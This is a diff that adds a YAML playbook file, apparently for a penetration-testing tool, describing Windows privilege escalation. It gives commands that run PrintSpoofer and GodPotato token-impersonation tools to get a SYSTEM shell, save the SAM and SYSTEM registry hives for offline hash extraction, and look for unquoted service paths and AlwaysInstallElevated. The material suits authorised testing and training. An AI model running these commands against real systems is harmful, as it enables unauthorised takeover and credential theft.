@@ -1,0 +1,90 @@
+id: phase-08-win-privesc
+title: Windows PrivEsc
+kind: methodology
+description: Elevate from standard unprivileged user or service account to NT AUTHORITY\SYSTEM via token impersonation, service misconfigurations, and registry keys.
+order: 8
+techniques:
+  - id: win-privesc-tokens
+    title: SeImpersonatePrivilege (PrintSpoofer / GodPotato)
+    phase: privesc
+    triggers:
+      requiresAnyFindings:
+        - se-impersonate
+      requiresShell: true
+      os:
+        - windows
+    commands:
+      - title: PrintSpoofer Execution (Server 2016 / 2019 / Windows 10)
+        cmd: .\PrintSpoofer64.exe -i -c "cmd.exe"
+        note: Spawn immediate interactive NT AUTHORITY\SYSTEM command prompt via print spooler named pipe.
+      - title: GodPotato Execution (Server 2019 / 2022 / Windows 11)
+        cmd: .\GodPotato-NET4.exe -cmd "cmd.exe /c whoami"
+        note: Execute command as SYSTEM via DCOM activation token theft.
+    produces:
+      - type: system-access
+        title: NT AUTHORITY\SYSTEM Shell Acquired
+    edges:
+      - type: leadsTo
+        target: post-exploit-sam
+        note: Elevates to SYSTEM allowing local SAM & LSA secret dumping
+      - type: leadsTo
+        target: post-exploit-sam
+        note: Dump local credentials and hashes as SYSTEM
+    priority: high
+    prerequisites:
+      - SeImpersonatePrivilege enabled in whoami /priv
+    purpose: Coerce elevated authentication from named pipes or DCOM to capture NT AUTHORITY\SYSTEM token and spawn an elevated command shell.
+    whatToLookFor:
+      - whoami returns NT AUTHORITY\SYSTEM
+  - id: win-privesc-sebackup
+    title: SeBackupPrivilege & SeRestorePrivilege
+    phase: privesc
+    triggers:
+      requiresAnyFindings:
+        - se-backup
+      requiresShell: true
+      os:
+        - windows
+    commands:
+      - title: Save SAM and SYSTEM Hives to Disk
+        cmd: reg save HKLM\SAM C:\Temp\sam.save & reg save HKLM\SYSTEM C:\Temp\system.save
+        note: Extract password hashes from registry using backup privileges.
+    edges:
+      - type: leadsTo
+        target: post-exploit-sam
+        note: Extract Administrator NTLM hashes offline
+    priority: high
+    prerequisites:
+      - SeBackupPrivilege enabled
+    purpose: Bypass standard file permissions to copy sensitive registry hives (SAM, SYSTEM) or Active Directory ntds.dit directly.
+    whatToLookFor:
+      - The operation completed successfully for both SAM and SYSTEM
+  - id: win-privesc-services
+    title: Unquoted Service Paths & Binary Permissions
+    phase: privesc
+    triggers:
+      requiresShell: true
+      os:
+        - windows
+    commands:
+      - title: Query Unquoted Service Paths
+        cmd: wmic service get name,displayname,pathname,startmode |findstr /i "auto" |findstr /i /v "c:\windows\\" |findstr /i /v """
+        note: Find auto-starting services with unquoted paths with spaces outside C:\Windows.
+      - title: Check AlwaysInstallElevated Registry Key
+        cmd: reg query HKLM\SOFTWARE\Policies\Microsoft\Windows\Installer /v AlwaysInstallElevated
+        note: Check if MSI installer packages execute with elevated SYSTEM rights for standard users.
+    produces:
+      - type: always-install-elevated
+        title: AlwaysInstallElevated Enabled
+    edges:
+      - type: leadsTo
+        target: post-exploit-sam
+        note: Dump local credentials once SYSTEM is achieved
+    priority: high
+    prerequisites:
+      - Interactive Windows shell
+    purpose: Identify services running as LocalSystem where the executable path has spaces and no quotes, or where the executable is writable by Users.
+    whatToLookFor:
+      - 'Path: C:\Program Files\My App\service.exe (spaces without quotes)'
+      - 'AlwaysInstallElevated: 0x1 in both HKLM and HKCU (instant SYSTEM via custom MSI)'
+triggers: {}
